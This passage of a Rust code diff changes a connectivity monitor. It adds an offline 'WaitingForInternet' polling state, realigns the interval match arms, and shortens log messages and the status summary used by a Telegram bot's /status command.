-                ConnectionState::Healthy  => Self::jittered_interval(BASE_CHECK_INTERVAL),
-                ConnectionState::Degraded => Self::jittered_interval(BASE_CHECK_INTERVAL / 2),
-                ConnectionState::Lost     => Self::jittered_interval(15), // Fast retry
-                ConnectionState::SlowPoll => Self::jittered_interval(SLOW_POLL_INTERVAL),
+                ConnectionState::WaitingForInternet => Self::jittered_interval(OFFLINE_POLL_INTERVAL),
+                ConnectionState::Healthy            => Self::jittered_interval(BASE_CHECK_INTERVAL),
+                ConnectionState::Degraded           => Self::jittered_interval(BASE_CHECK_INTERVAL / 2),
+                ConnectionState::Lost               => Self::jittered_interval(15),
+                ConnectionState::SlowPoll           => Self::jittered_interval(SLOW_POLL_INTERVAL),
             };
-
             sleep(interval).await;
         }
     }
 
-    /// Stop the monitoring loop gracefully.
+    /// Stop monitoring.
     pub fn stop_monitoring(&self) {
-        info!("[ConnMon] Stop requested — state was {}", self.state);
+        info!("[ConnMon] Stopping (state: {})", self.state);
         self.is_monitoring.store(false, Ordering::Relaxed);
     }
 
-    /// Current connection state for Telegram status reporting.
+    /// Status for Telegram bot `/status` command.
     pub fn status_summary(&self) -> String {
         format!(
-            "📡 Connectivity Monitor\n\
+            " Connectivity\n\
              ├ State: {}\n\
              ├ Score: {}/{}\n\
              ├ Failures: {}\n\
